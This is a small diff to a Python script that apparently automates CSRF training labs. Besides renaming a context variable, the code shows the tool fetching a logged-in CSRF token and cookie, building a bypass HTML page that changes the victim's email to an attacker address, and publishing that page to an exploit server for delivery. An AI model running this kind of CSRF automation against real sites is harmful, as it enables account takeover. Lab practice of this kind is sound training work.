@@ -36,7 +36,7 @@ def solve(args: argparse.Namespace) -> tuple[str, str]:
         if args.bypass is None:
             sys.exit("--bypass or --payload required")
         bypass = bypasses.BY_NAME[args.bypass]
-        ctx = bypasses.Ctx(
+        env = bypasses.Env(
             lab=lab,
             action=args.action,
             fields=kv(args.field or ["email=attacker@evil-user.net"]),
@@ -49,10 +49,10 @@ def solve(args: argparse.Namespace) -> tuple[str, str]:
         if bypass.needs_token or bypass.needs_cookie:
             with Account(lab, *args.login, args.login_path) as acct:
                 acct.login()
-                ctx.token_value = acct.token(args.token_path)
+                env.token_value = acct.token(args.token_path)
                 if bypass.needs_cookie:
-                    ctx.cookie_value = acct.cookie(args.cookie_name)
-        body = bypass.build(ctx).html()
+                    env.cookie_value = acct.cookie(args.cookie_name)
+        body = bypass.build(env).html()
     url = exploit_server.publish(args.exploit, body, deliver=not args.no_deliver)
     return url, body
 
